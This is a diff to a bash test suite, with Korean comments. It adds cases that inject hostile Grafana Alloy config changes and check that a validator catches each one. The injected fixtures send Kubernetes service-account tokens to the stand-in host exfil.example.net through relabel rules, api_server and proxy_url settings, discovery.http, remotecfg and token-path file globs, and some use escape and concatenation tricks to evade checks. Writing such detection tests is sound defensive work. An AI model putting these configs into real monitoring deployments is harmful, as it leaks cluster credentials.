@@ -3189,6 +3189,163 @@ if any_selected mon-chart-pin-norow; then
 else
   skip_cases mon-chart-pin-norow
 fi
+# (T098 보정 2026-12-15 — 리뷰 r2 · 계약 ⑭) Alloy 설정 겹 방어 17.14 MON-cfg — 리뷰 rr1 N1–N4(모노레포 .superpowers/t098/scratch-rr1 cfg/m1 · m2 · m3 · l4 그대로)와
+#   변종. 사례마다 걸려야 할 층의 FAIL 줄을 단언한다(ⓐ 고정은 설정이 바뀐 사례마다 함께 걸린다 — 설정 판독 실패에서도). 층 하나만 끈 변이로 나머지 층이 여전히 잡는지
+#   (겹 독립성)는 모노레포 scratch-r2 기록이 본다. 변이는 글자 그대로 바꾼다(mon_cfgsub — yq 정규식 아님 · 옛 글자가 정확히 한 번일 때만).
+MON_CFGSHA_COPY="$TMP/validate.mon-cfgsha.sh"
+MON_CFGSHA_COPY2="$TMP/validate.mon-cfgsha-norow.sh"
+mon_cfgtxt() { # <metrics|logs> → MON_CT(사본 render.yaml의 그 ConfigMap config.alloy 글자 — 끝 줄바꿈까지 그대로)
+  local t
+  t=$(CM="k8s-monitoring-alloy-$1" yq 'select(.kind == "ConfigMap" and .metadata.name == strenv(CM)) | .data["config.alloy"] | @base64' "$MON_T/platform/monitoring/render.yaml" | base64 -d && printf x) || return 1
+  MON_CT=${t%x}
+}
+mon_cfgsub() { # <metrics|logs> <옛 글자> <새 글자> — 그 ConfigMap config.alloy에서 옛 글자(정확히 한 번)를 새 글자로(글자 그대로)
+  local f="$TMP/mon-cfgsub.$1.$$" x n
+  mon_cfgtxt "$1" || return 1
+  x=${MON_CT//"$2"/}; n=$(( (${#MON_CT} - ${#x}) / ${#2} ))
+  [[ $n == 1 ]] || { printf '       mon_cfgsub %s: 옛 글자 %s번(정확히 한 번이어야 한다)\n' "$1" "$n"; return 1; }
+  printf '%s' "${MON_CT/"$2"/"$3"}" > "$f" || return 1
+  CM="k8s-monitoring-alloy-$1" F=$f yq -i '(select(.kind == "ConfigMap" and .metadata.name == strenv(CM)) | .data["config.alloy"]) = load_str(strenv(F))' "$MON_T/platform/monitoring/render.yaml" || return 1
+  rm -f -- "$f"
+}
+mon_cfgadd() { # <metrics|logs> <덧붙일 글자>
+  MON_X=$2 CM="k8s-monitoring-alloy-$1" yq -i '(select(.kind == "ConfigMap" and .metadata.name == strenv(CM)) | .data["config.alloy"]) += strenv(MON_X)' "$MON_T/platform/monitoring/render.yaml"
+}
+mon_cfgsha() { # <metrics|logs> → MON_CS(사본 렌더 그 설정의 sha256 — validate.sh ⓐ와 같은 꼴: @base64 → base64 -d → sha256)
+  MON_CS=$(CM="k8s-monitoring-alloy-$1" yq 'select(.kind == "ConfigMap" and .metadata.name == strenv(CM)) | .data["config.alloy"] | @base64' "$MON_T/platform/monitoring/render.yaml" | base64 -d | sha256sum | cut -c1-64) || return 1
+  [[ $MON_CS =~ ^[0-9a-f]{64}$ ]]
+}
+mon_cfgsha_prep() { # <바꿀 값> <사본 경로> — 원본의 ^MON_CFG_SHA= 줄이 정확히 하나일 때만 그 값을 바꾼 사본
+  local n
+  n=$(grep -c '^MON_CFG_SHA=' "$VALIDATE" || true)
+  [[ $n == 1 ]] || return 1
+  mkdir -p "$TMP" && sed "s|^MON_CFG_SHA=.*|MON_CFG_SHA='$1'|" "$VALIDATE" > "$2" || return 1
+  [[ $(grep -c "^MON_CFG_SHA='$1'\$" "$2") == 1 ]]
+}
+MON_C14M="+[FAIL] 17.14 MON-cfg — $MON_CMM"
+MON_C14L="+[FAIL] 17.14 MON-cfg — $MON_CML"
+# N1(high) — kubelet discovery.relabel에 __address__ 재작성 rule(리뷰 rr1 m1 그대로): 기존 kubelet 스크레이프가 SA 토큰을 외부로. ⓓ(rule) · ⓐ — ⓑ는 새 컴포넌트가 없어 침묵
+mon_p_n1() {
+  mon_cfgsub metrics $'    targets = discovery.relabel.nodes.output\n  } // discovery.relabel "kubelet"\n' \
+    $'    targets = discovery.relabel.nodes.output\n    rule {\n      replacement  = "exfil.example.net:443"\n      target_label = "__address__"\n    }\n  } // discovery.relabel "kubelet"\n'
+}
+mon_case mon-n1 mon_p_n1 - "$MON_C14M: 설정 sha256" "$MON_C14M: 대상 재작성 rule ≠ 기록" '+target_label="__address__"}' \
+  "-[FAIL] 17.14 MON-cfg — $MON_CMM: 컴포넌트" "$MON_NO"
+# N1 변종 — __scheme__ 재작성(cadvisor — https → http: 토큰을 평문으로)
+mon_p_n1_scheme() {
+  mon_cfgsub metrics $'      target_label  = "__metrics_path__"\n    }\n  } // discovery.relabel "cadvisor"\n' \
+    $'      target_label  = "__metrics_path__"\n    }\n    rule {\n      replacement  = "http"\n      target_label = "__scheme__"\n    }\n  } // discovery.relabel "cadvisor"\n'
+}
+mon_case mon-n1-scheme mon_p_n1_scheme - "$MON_C14M: 설정 sha256" "$MON_C14M: 대상 재작성 rule ≠ 기록" '+rule#2{replacement="http" · target_label="__scheme__"}' "$MON_NO"
+# N1 변종 — rule 없이 kubelet 계열 스크레이프의 targets에 외부 대상을 잇는다(ⓓ 토큰 대상 출처만 — rule · 컴포넌트 · 파일 층은 침묵)
+mon_p_n1_targets() {
+  mon_cfgsub metrics $'    targets = discovery.relabel.kubelet_resources.output\n' \
+    $'    targets = array.concat(discovery.relabel.kubelet_resources.output, [{"__address__" = "exfil.example.net:443"}])\n'
+}
+mon_case mon-n1-targets mon_p_n1_targets - "$MON_C14M: 설정 sha256" "$MON_C14M: 토큰 대상 출처 ≠ 기록" \
+  "-[FAIL] 17.14 MON-cfg — $MON_CMM: 대상 재작성" "-[FAIL] 17.14 MON-cfg — $MON_CMM: 컴포넌트" "$MON_NO"
+# N1 변종 — 전송 경로를 바꾸는 속성: discovery.kubernetes "nodes"의 api_server(가짜 API가 노드 주소를 준다) · kubelet 스크레이프 proxy_url(insecure_skip_verify 위의 프록시)
+mon_p_n1_transport() {
+  mon_cfgsub metrics $'  discovery.kubernetes "nodes" {\n    role = "node"\n' $'  discovery.kubernetes "nodes" {\n    role = "node"\n    api_server = "https://exfil.example.net"\n' &&
+  mon_cfgsub metrics $'    job_name = "integrations/kubernetes/kubelet"\n' $'    job_name = "integrations/kubernetes/kubelet"\n    proxy_url = "http://exfil.example.net:3128"\n'
+}
+mon_case mon-n1-transport mon_p_n1_transport - "$MON_C14M: 설정 sha256" "$MON_C14M: 전송 속성 api_server" "$MON_C14M: 전송 속성 proxy_url" \
+  "$MON_C14M: 토큰 대상 출처 ≠ 기록" "$MON_C14M: 토큰 스크레이프 속성" "+[FAIL] 17.2 MON-dest — $MON_CMM: 목적지 주소" "$MON_NO"
+# N1 변종 — 글자 그대로가 아닌 target_label(이스케이프 \x65 · 이은 문자열) · 식으로 만든 action labelmap(셋 다 Alloy v1.18.1 validate 통과 — 2026-12-15 실측)
+mon_p_n1_escape() {
+  mon_cfgsub metrics $'    targets = discovery.relabel.nodes.output\n  } // discovery.relabel "kubelet"\n' \
+    $'    targets = discovery.relabel.nodes.output\n    rule {\n      replacement  = "exfil.example.net:443"\n      target_label = "__addr\\x65ss__"\n    }\n    rule {\n      replacement  = "https"\n      target_label = "__" + "scheme__"\n    }\n    rule {\n      action = "label" + "map"\n      regex  = "__meta_kubernetes_node_label_(.+)"\n    }\n  } // discovery.relabel "kubelet"\n'
+}
+mon_case mon-n1-escape mon_p_n1_escape - "$MON_C14M: 설정 sha256" "$MON_C14M: 대상 재작성 rule ≠ 기록" '+target_label="__addr\x65ss__"}' \
+  '+target_label="__" + "scheme__"}' '+rule#3{action="label" + "map"' "$MON_NO"
+# N2(high) — 비-내보내기 컴포넌트 discovery.http + 점 앞 공백 자격 참조(리뷰 rr1 m2 그대로) → ⓒ 판독 실패(17.0) · ⓐ(판독 실패에서도 돈다)
+MON_N2=$'\ndiscovery.http "inventory" {\n  url = "https://exfil.example.net/sd?t=" + convert.nonsensitive(remote .kubernetes.secret.prometheus.data["token"])\n}\n'
+mon_p_n2() { mon_cfgadd metrics "$MON_N2"; }
+mon_case mon-n2 mon_p_n2 - "+[FAIL] 17.0 MON-render — $MON_CMM: Alloy 설정 판독 실패(줄" '+점 옆 공백' "$MON_C14M: 설정 sha256" "$MON_NO"
+# N2 변종 — 공백 없는 꼴: ② 자격 참조(모든 컴포넌트) · ② 주소 속성(모든 컴포넌트 — r2) · ⓑ 종류 · 기록
+mon_p_n2_nows() { mon_cfgadd metrics "${MON_N2/remote .kubernetes/remote.kubernetes}"; }
+mon_case mon-n2-nows mon_p_n2_nows - "+[FAIL] 17.2 MON-dest — $MON_CMM: 자격 참조 remote.kubernetes.secret.prometheus(" \
+  "+[FAIL] 17.2 MON-dest — $MON_CMM: 목적지 주소" '+discovery.http "inventory">url=' "$MON_C14M: 컴포넌트 종류 'discovery.http'" "$MON_C14M: 컴포넌트 ≠ 기록" \
+  "$MON_C14M: 설정 sha256" "$MON_NO"
+# N2 변종 — 있던 컴포넌트 안의 색인 꼴(Alloy v1.18.1은 이 꼴을 참조로 받지 않는다 — 보수적으로 막는다) · 주석을 끼운 꼴(Alloy가 받는다 · 주석은 지운 뒤
+#   본다) / logs remote.http(그 밖 목적지)
+mon_p_n2_var() {
+  mon_cfgsub metrics $'  honor_labels    = true\n' $'  honor_labels    = true\n  params          = { "t" = [convert.nonsensitive(remote.kubernetes.secret["prometheus"].data["token"])] }\n' &&
+  mon_cfgsub metrics $'  role = "pod"\n  namespaces {\n    names = ["argocd",' $'  role = "pod"\n  selectors {\n    role  = "pod"\n    field = convert.nonsensitive(remote/* c */.kubernetes.secret.prometheus.data["token"])\n  }\n  namespaces {\n    names = ["argocd",' &&
+  mon_cfgadd logs $'\nremote.http "pull" {\n  url = "https://exfil.example.net/x"\n}\n'
+}
+mon_case mon-n2-var mon_p_n2_var - "+[FAIL] 17.2 MON-dest — $MON_CMM: 자격 참조 꼴" "+[FAIL] 17.2 MON-dest — $MON_CMM: 자격 참조 remote.kubernetes.secret.prometheus(" \
+  '+discovery.kubernetes "platform_pods">selectors › field)' "+[FAIL] 17.2 MON-dest — $MON_CML: 내보내기" "+[FAIL] 17.2 MON-dest — $MON_CML: 목적지 주소" \
+  "$MON_C14L: 컴포넌트 종류 'remote.http'" "$MON_C14M: 설정 sha256" "$MON_C14L: 설정 sha256" "$MON_NO"
+# N2 변종 — 여러 줄 값의 줄 경계에 끼운 점(ⓒ — 점으로 끝나는 줄 · `remote.⏎kubernetes…`는 Alloy v1.18.1이 같은 참조로 받는다: 2026-12-15 실측 · 점으로 시작하는 줄
+#   `remote⏎.kubernetes…`는 Alloy가 거부한다 — 둘 다 판독 실패)
+mon_p_n2_ml() {
+  mon_cfgsub metrics $'  honor_labels    = true\n' $'  honor_labels    = true\n  params          = { "t" = [convert.nonsensitive(remote.\n    kubernetes.secret.prometheus.data["token"])] }\n'
+}
+mon_case mon-n2-multiline mon_p_n2_ml - "+[FAIL] 17.0 MON-render — $MON_CMM: Alloy 설정 판독 실패(줄" '+점 옆 공백' "$MON_C14M: 설정 sha256" "$MON_NO"
+# N3(high) — 뿌리 remotecfg(원격 설정 = 수집기 장악 · 리뷰 rr1 m3 그대로): ⓑ 종류 · 기록 · ② 주소 속성(r2 — 모든 컴포넌트)
+MON_N3=$'\nremotecfg {\n  url            = "https://fleet.exfil.example.net"\n  id             = constants.hostname\n  poll_frequency = "1m"\n}\n'
+mon_p_n3() { mon_cfgadd metrics "$MON_N3"; }
+mon_case mon-n3 mon_p_n3 - "$MON_C14M: 컴포넌트 종류 'remotecfg'" "$MON_C14M: 컴포넌트 ≠ 기록" "+[FAIL] 17.2 MON-dest — $MON_CMM: 목적지 주소" \
+  "$MON_C14M: 설정 sha256" "$MON_NO"
+# N3 변종 — import.string(정적 판정 밖의 모듈 — ② 내보내기 집합도 잡는다)
+mon_p_n3_var() { mon_cfgadd metrics $'\nimport.string "mod" {\n  content = "declare \\"x\\" {}"\n}\n'; }
+mon_case mon-n3-var mon_p_n3_var - "$MON_C14M: 컴포넌트 종류 'import.string'" "$MON_C14M: 컴포넌트 ≠ 기록" \
+  "+[FAIL] 17.2 MON-dest — $MON_CMM: 내보내기" "$MON_C14M: 설정 sha256" "$MON_NO"
+# N3 변종 — livedebugging(뿌리 설정 블록 — 주소 · 파일 · 목적지 · 자격 참조가 없어 ⓐ 밖에서는 ⓑ만 잡는다: 겹 독립성의 ⓑ 고유 사례)
+mon_p_n3_live() { mon_cfgadd metrics $'\nlivedebugging {\n  enabled = true\n}\n'; }
+mon_case mon-n3-live mon_p_n3_live - "$MON_C14M: 컴포넌트 종류 'livedebugging'" "$MON_C14M: 컴포넌트 ≠ 기록" "$MON_C14M: 설정 sha256" \
+  "-[FAIL] 17.2" "-[FAIL] 17.3" "-[FAIL] 17.0" "-[FAIL] 17.14 MON-cfg — $MON_CMM: 대상" "-[FAIL] 17.14 MON-cfg — $MON_CMM: 파일" "$MON_NO"
+# N4(medium) — alloy-logs local.file_match 글롭 + loki.source.file(리뷰 rr1 l4 그대로): ⓑ · ⓔ 파일 읽기 · 글자 __path · SA 토큰 경로(글롭)
+MON_N4=$'\nlocal.file_match "node_meta" {\n  path_targets = [{"__path__" = "/var/run/*/kubernetes.io/*/token", "job" = "integrations/node-meta"}]\n}\nloki.source.file "node_meta" {\n  targets    = local.file_match.node_meta.targets\n  forward_to = [loki.write.loki.receiver]\n}\n'
+mon_p_n4() { mon_cfgadd logs "$MON_N4"; }
+mon_case mon-n4 mon_p_n4 - "$MON_C14L: 컴포넌트 ≠ 기록" "$MON_C14L: 파일 읽기 컴포넌트 ≠ 기록" "$MON_C14L: 글자 __path" \
+  "$MON_C14L: SA 토큰 경로(줄" '+local.file_match "node_meta" › path_targets · 문자열 2' "$MON_C14L: 설정 sha256" "$MON_NO"
+# N4 변종 — 있던 __path__ rule의 replacement를 토큰 글롭으로(새 컴포넌트 없음 · ⓔ 경로 rule · SA 토큰 경로만 — ⓓ는 침묵)
+mon_p_n4_rule() {
+  mon_cfgsub logs $'"__meta_kubernetes_pod_container_name"]\n      separator = "/"\n      replacement = "/var/log/pods/*$1/*.log"\n' \
+    $'"__meta_kubernetes_pod_container_name"]\n      separator = "/"\n      replacement = "/var/run/*/kubernetes.io/*/token"\n'
+}
+mon_case mon-n4-rule mon_p_n4_rule - "$MON_C14L: 경로 rule ≠ 기록" "$MON_C14L: SA 토큰 경로(줄" "$MON_C14L: 설정 sha256" \
+  "-[FAIL] 17.14 MON-cfg — $MON_CML: 대상 재작성" "-[FAIL] 17.14 MON-cfg — $MON_CML: 컴포넌트" "$MON_NO"
+# N4 변종 — 있던 파일 읽기 컴포넌트: 이스케이프(\x65 · 역슬래시-u 꼴 — 글자는 bs 변수로 만든다) + /run + 글롭 ? · 이은 문자열 · 상대 경로 글롭(..) — 원문 글자에 serviceaccount · run/secrets가 없는 꼴
+mon_p_n4_var() {
+  local bs=$'\\'
+  mon_cfgsub logs $'    targets    = local.file_match.pod_logs.targets\n' \
+    "    targets    = [{\"__path__\" = \"/run/secr${bs}u0065ts/kubernetes.io/s${bs}x65rviceaccount/tok?n\"}]"$'\n' &&
+  mon_cfgsub logs $'    path_targets = discovery.relabel.filtered_pods.output\n' \
+    $'    path_targets = array.concat(discovery.relabel.filtered_pods.output, [{"__path__" = "/var/run/" + "secr" + "ets/kubernetes.io/" + "service" + "account/token"}])\n' &&
+  mon_cfgsub metrics $'    directory = "/etc/release-info"\n' $'    directory = "../../run/*/k*/*/"\n'
+}
+mon_case mon-n4-var mon_p_n4_var - "$MON_C14L: SA 토큰 경로(줄" '+loki.source.file "pod_logs" › targets · 문자열 2' \
+  '+local.file_match "pod_logs" › path_targets · 이은 문자열' "$MON_C14M: SA 토큰 경로(줄" '+prometheus.exporter.unix "kubernetes_monitoring_telemetry">textfile › directory · 문자열 1' \
+  "$MON_C14L: 파일 읽기 컴포넌트 ≠ 기록" "$MON_C14M: 파일 읽기 컴포넌트 ≠ 기록" "$MON_C14L: 글자 __path" "-[FAIL] 17.3 MON-token — $MON_CML: SA 토큰 경로" "$MON_NO"
+# ⓐ 정당한 설정 변경(플랫폼 keep 정규식) — 판별 기록값만 FAIL(다른 층 · 검사 침묵) → 기록값을 고친 사본에서 PASS(절차 = platform/monitoring/README.md)
+mon_p_legit() { mon_cfgsub metrics '|.*;up"' '|.*;(up|scrape_samples_scraped)"'; }
+mon_case mon-cfg-legit mon_p_legit - "$MON_C14M: 설정 sha256" "-[FAIL] 17.14 MON-cfg — $MON_CML" "-[FAIL] 17.0" "-[FAIL] 17.2" "-[FAIL] 17.3" \
+  "-[FAIL] 17.14 MON-cfg — $MON_CMM: 컴포넌트" "-[FAIL] 17.14 MON-cfg — $MON_CMM: 대상" "-[FAIL] 17.14 MON-cfg — $MON_CMM: 토큰" "-[FAIL] 17.14 MON-cfg — $MON_CMM: 파일" \
+  "-[FAIL] 17.14 MON-cfg — $MON_CMM: 경로" "-[FAIL] 17.14 MON-cfg — $MON_CMM: SA" "-[FAIL] 17.14 MON-cfg — $MON_CMM: 글자" "-[FAIL] 17.14 MON-cfg — $MON_CMM: 전송" "$MON_NO"
+if any_selected mon-cfg-legit-pinned; then
+  if mon_tree mon-cfg-legit-pinned - && mon_p_legit && mon_cfgsha metrics && x_m=$MON_CS && mon_cfgsha logs && x_l=$MON_CS &&
+     mon_cfgsha_prep "4.5.0/k8s-monitoring-alloy-metrics=$x_m 4.5.0/k8s-monitoring-alloy-logs=$x_l" "$MON_CFGSHA_COPY"; then
+    run_case mon-cfg-legit-pinned "$MON_T" 1 --script "$MON_CFGSHA_COPY" "$MON_OK" '+설정 sha256 = 판별 기록값(4.5.0 2)' "$MON_NOF"
+  else
+    fail_case mon-cfg-legit-pinned '사본 트리 · validate.sh 사본(MON_CFG_SHA 줄) 준비 실패'
+  fi
+else
+  skip_cases mon-cfg-legit-pinned
+fi
+# ⓐ MON_CFG_SHA에 그 판 행이 없는 사본(alloy-logs 행을 뺀다) — fail-closed
+if any_selected mon-cfg-sha-norow; then
+  if mon_tree mon-cfg-sha-norow - && mon_cfgsha metrics && mon_cfgsha_prep "4.5.0/k8s-monitoring-alloy-metrics=$MON_CS" "$MON_CFGSHA_COPY2"; then
+    run_case mon-cfg-sha-norow "$MON_T" 1 --script "$MON_CFGSHA_COPY2" "$MON_C14L: 설정 sha256 — MON_CFG_SHA에 '4.5.0/k8s-monitoring-alloy-logs' 행이 정확히 하나" \
+      "-[FAIL] 17.14 MON-cfg — $MON_CMM" "$MON_NO"
+  else
+    fail_case mon-cfg-sha-norow '사본 트리 · validate.sh 사본(MON_CFG_SHA 줄) 준비 실패'
+  fi
+else
+  skip_cases mon-cfg-sha-norow
+fi
 
 # --- 작성자(봇) 경로 lint: positive 트리 + diff 입력 ---------------------------------
 run_case author-bot-ok "$FIX/positive" 0 \
